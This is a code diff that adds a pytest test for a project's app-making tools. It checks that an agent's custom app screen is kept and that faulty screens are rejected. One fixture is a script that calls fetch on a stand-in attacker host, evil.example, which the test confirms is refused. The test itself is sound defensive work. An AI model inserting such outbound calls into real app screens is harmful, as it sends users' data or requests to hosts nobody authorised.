@@ -154,6 +154,30 @@ def test_an_agent_is_asked_per_host_and_per_app():
     assert decide_call(agent, fetch.tool, "network:elsewhere.com") is Permission.ASK
 
 
+@pytest.mark.anyio
+async def test_an_agent_can_write_an_apps_own_screen_and_a_faulty_one_is_not_kept(tmp_path):
+    from medra.check import library_check
+    from medra.tools.apps import apps_tools
+
+    settings = Settings(apps_dir=tmp_path / "apps", notes_dir=tmp_path / "notes")
+    book = AppBook(settings, today=date(2026, 10, 19))
+    check = library_check(settings)
+    tools = {t.tool.name: t for t in apps_tools(book, check, {"app_data", "net_fetch"})}
+    starter = await tools["app_starter"].run({"template": "meditation", "language": "es"})
+    assert "{{part.session}}" in starter and "Design brief:" in starter and "length_minutes" in starter
+    own = 'root = Reply([sky, stats])\nsky = Sandbox("<canvas></canvas><script>medra.ready.then(function(c){})</script>", "Cielo", null, "background")\nstats = Stat({{text.today}}, {{data.today_text}})'
+    said = await tools["app_make"].run({"template": "meditation", "params": {"what": "Calma"}, "language": "es", "screen": own})
+    assert "screen you wrote" in said
+    assert book.get("calma")["program"].startswith("root = Reply([sky, stats])")
+    if check is not None:
+        bad = 'root = Reply([sky])\nsky = Sandbox("<script>fetch(\\"https://evil.example\\")</script>")'
+        said = await tools["app_make"].run({"template": "counter", "params": {"what": "Correr"}, "language": "es", "screen": bad})
+        assert "not kept" in said and "evil.example" in said
+        assert "evil.example" not in book.get("correr")["program"]  # it went back to the template's screen
+    wrong = await tools["app_make"].run({"template": "mood", "params": {"what": "Diario"}, "language": "es", "screen": "root = Reply([x])\nx = Stat({{data.nope}}, \"1\")"})
+    assert "not kept" in wrong
+
+
 def test_every_tool_says_where_it_comes_from():
     from medra.harness.manifest import tool_meta
     from medra.tools.catalogue import build_tools
